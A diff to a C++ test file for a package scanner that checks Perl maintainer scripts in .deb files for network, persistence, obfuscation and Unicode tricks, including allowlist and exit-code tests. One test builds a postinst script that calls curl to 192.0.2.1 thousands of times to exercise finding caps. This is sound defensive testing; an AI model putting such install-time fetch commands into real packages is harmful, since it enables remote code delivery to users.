@@ -225,7 +225,7 @@ TEST_CASE("The coverage gate never reports unanalysed scripts as clean",
   diff.package_kind = ArtifactKind::DebPackage;
   diff.path = corpus_dir() / "zipslip.deb";
   diff.sha256 = sha256_file(diff.path).value();
-  diff.baseline_path = corpus_dir() / "clean.deb";
+  diff.baseline_path = corpus_dir() / "postinst-perl.deb";  // Phase 4C: a gap in the baseline
   diff.baseline_sha256 = sha256_file(*diff.baseline_path).value();
   auto d = b.backend->analyze(diff, rules::Limits{});
   REQUIRE_FALSE(d.has_value());
@@ -599,4 +599,151 @@ TEST_CASE("Noisy packages stay within the Phase 4A finding caps", "[backend][pha
   CHECK(counts.at("FS-PERM-003") == analyzers::kMaxFsFindingsPerRule);
   CHECK(run->findings.size() <= sandbox::ipc::kMaxWorkerFindings);
   CHECK(b.workspaces_empty());
+}
+
+// --- Phase 4B: Perl maintainer scripts ----------------------------------------------
+
+TEST_CASE("Perl maintainer scripts are analysed inside Worker B with member-digest binding",
+          "[backend][perl]") {
+  Backend b;
+  // A debconf config script and a Perl postinst: both certified by the Perl analyzer.
+  auto clean = b.run("config-perl.deb", ArtifactKind::DebPackage);
+  REQUIRE(clean.has_value());
+  CHECK(clean->findings.empty());
+  REQUIRE(clean->script_coverage.size() == 2);
+  for (const analyzers::ScriptCoverage& c : clean->script_coverage) {
+    CHECK(c.status == analyzers::CoverageStatus::Analyzed);
+    CHECK(c.analyzer == analyzers::ScriptAnalyzer::Perl);
+  }
+
+  const std::vector<std::tuple<std::string, std::string, Severity>> cases = {
+      {"postinst-perl-socket.deb", "PERL-NET-001", Severity::Critical},
+      {"postinst-perl-socket.deb", "PERL-EXEC-001", Severity::Critical},
+      {"postinst-perl-preload.deb", "AST-PERSIST-001", Severity::Critical},
+      {"postinst-perl-curl.deb", "AST-NET-001", Severity::Critical},
+      {"postinst-perl-bidi.deb", "AST-UNI-001", Severity::Critical},
+  };
+  for (const auto& [name, rule, severity] : cases) {
+    INFO(name << " " << rule);
+    auto run = b.run(name, ArtifactKind::DebPackage);
+    REQUIRE(run.has_value());
+    REQUIRE(run->script_coverage.size() == 1);
+    CHECK(run->script_coverage.front().status == analyzers::CoverageStatus::Analyzed);
+    CHECK(run->script_coverage.front().analyzer == analyzers::ScriptAnalyzer::Perl);
+    const auto& entry = run->manifest.entries[run->manifest.script_entries.front()];
+    std::optional<Severity> worst;
+    for (const Finding& f : run->findings) {
+      CHECK(f.category == Category::Script);
+      CHECK(f.artifact_path == "control/postinst");
+      CHECK(f.artifact_sha256 == *entry.sha256);
+      CHECK(f.location.has_value());
+      if (f.rule_id == rule && (!worst.has_value() || f.severity > *worst)) {
+        worst = f.severity;
+      }
+    }
+    CHECK(worst == std::optional<Severity>(severity));
+  }
+
+  // Unverifiable Perl: the worker reports the gap, the gate fails the scan closed.
+  const auto analyze = [&](const std::string& name) {
+    orchestrator::ArtifactDescriptor d;
+    d.kind = ArtifactKind::DebPackage;
+    d.path = corpus_dir() / name;
+    d.sha256 = sha256_file(d.path).value();
+    return b.backend->analyze(d, rules::Limits{});
+  };
+  for (const auto& [name, reason] :
+       {std::pair{"postinst-perl.deb", "eval of decoded or packed data"},
+        std::pair{"postinst-perl-filter.deb", "Filter::cpp"}}) {
+    INFO(name);
+    auto run = b.run(name, ArtifactKind::DebPackage);
+    REQUIRE(run.has_value());
+    REQUIRE(run->script_coverage.size() == 1);
+    CHECK(run->script_coverage.front().status == analyzers::CoverageStatus::Unanalyzable);
+    CHECK(run->script_coverage.front().analyzer == analyzers::ScriptAnalyzer::Perl);
+    CHECK(run->script_coverage.front().detail.find(reason) != std::string::npos);
+    auto gated = analyze(name);
+    REQUIRE_FALSE(gated.has_value());
+    CHECK(gated.error().code == ErrorCode::InternalAnalyzerUnavailable);
+    CHECK(gated.error().message.find("control/postinst (maintainer script: perl script not "
+                                     "verifiable") != std::string::npos);
+    CHECK(gated.error().message.find("NOT fully verified") != std::string::npos);
+  }
+  auto packed = analyze("postinst-perl.deb");
+  REQUIRE_FALSE(packed.has_value());
+  CHECK(packed.error().message.find("critical PERL-OBF-001") != std::string::npos);
+  CHECK(b.workspaces_empty());
+}
+
+TEST_CASE("Perl maintainer scripts drive exact exit codes and member-digest allowlisting",
+          "[backend][perl][pipeline]") {
+  const auto scan = [](const std::string& name, rules::Policy policy = {}) {
+    policy.sandbox = test::test_sandbox_settings();
+    BackendConfig config;
+    config.profile = policy.profile;
+    config.sandbox = policy.sandbox;
+    orchestrator::Pipeline pipeline{policy, std::make_unique<SandboxedAnalysisBackend>(config)};
+    return pipeline.scan_package(corpus_dir() / name, orchestrator::ScanOptions{});
+  };
+  const std::map<std::string, ExitCode> expected = {
+      {"config-perl.deb", ExitCode::Clean},
+      {"postinst-perl-socket.deb", ExitCode::Critical},
+      {"postinst-perl-preload.deb", ExitCode::Critical},
+      {"postinst-perl-curl.deb", ExitCode::Critical},
+      {"postinst-perl-bidi.deb", ExitCode::Critical},
+      {"postinst-perl.deb", ExitCode::SecurityAbort},
+      {"postinst-perl-filter.deb", ExitCode::SecurityAbort},
+  };
+  for (const auto& [name, code] : expected) {
+    INFO(name);
+    auto r = scan(name);
+    const ExitCode got = r.has_value() ? r->assessment.exit_code : r.error().exit_code();
+    CHECK(got == code);
+  }
+  // AST-PERSIST-001 reported for the Perl postinst is pinned to that member.
+  const Sha256Digest member = test::digest_of(corpus::scripts::perl_preload_postinst());
+  rules::Policy pinned;
+  pinned.allowlist.push_back(rules::AllowlistEntry{"AST-PERSIST-001", member,
+                                                   std::string("packguard-fixture"), "reviewed"});
+  auto ok = scan("postinst-perl-preload.deb", pinned);
+  REQUIRE(ok.has_value());
+  CHECK(ok->assessment.exit_code == ExitCode::Clean);
+  CHECK(ok->assessment.counts.suppressed == 1);
+  rules::Policy wrong;
+  wrong.allowlist.push_back(rules::AllowlistEntry{
+      "AST-PERSIST-001", sha256_file(corpus_dir() / "postinst-perl-preload.deb").value(),
+      std::string("packguard-fixture"), "reviewed"});
+  auto blocked = scan("postinst-perl-preload.deb", wrong);
+  REQUIRE(blocked.has_value());
+  CHECK(blocked->assessment.exit_code == ExitCode::Critical);
+}
+
+TEST_CASE("Noisy Perl scripts stay within the finding caps without protocol errors",
+          "[backend][perl][caps]") {
+  // 9000 computed commands and 9000 downloads: the Perl analyzer's own caps
+  // and the shell analyzer's caps on the rendered commands bound the output.
+  std::string script = "#!/usr/bin/perl\nuse strict;\n";
+  for (int i = 0; i < 9000; ++i) {
+    script += "system($c" + std::to_string(i) + ");\nmy $o" + std::to_string(i) +
+              " = qx(curl -s http://192.0.2.1/" + std::to_string(i) + ");\n";
+  }
+  test::TempDir dir;
+  const fs::path deb = dir / "noisy-perl.deb";
+  corpus::DebSpec spec;
+  spec.control = {corpus::file("./control", corpus::control_file("packguard-fixture")),
+                  corpus::file("./postinst", script, 0755)};
+  spec.data = {corpus::dir("./usr/", 0755)};
+  test::write_file(deb, corpus::build_deb(spec));
+  fs::permissions(dir.path(), fs::perms::owner_all | fs::perms::group_read | fs::perms::group_exec |
+                                  fs::perms::others_read | fs::perms::others_exec);
+  Backend b;
+  auto run = b.backend->run_container_analysis(ArtifactKind::DebPackage, deb,
+                                               sha256_file(deb).value(), rules::Limits{});
+  REQUIRE(run.has_value());
+  REQUIRE(run->script_coverage.size() == 1);
+  CHECK(run->script_coverage.front().status == analyzers::CoverageStatus::Analyzed);
+  const auto counts = rule_counts(run->findings);
+  CHECK(counts.at("PERL-EXEC-002") == analyzers::kMaxScriptFindingsPerRulePerScript);
+  CHECK(counts.at("AST-NET-001") == analyzers::kMaxScriptFindingsPerRulePerScript);
+  CHECK(run->findings.size() <= sandbox::ipc::kMaxWorkerFindings);
 }
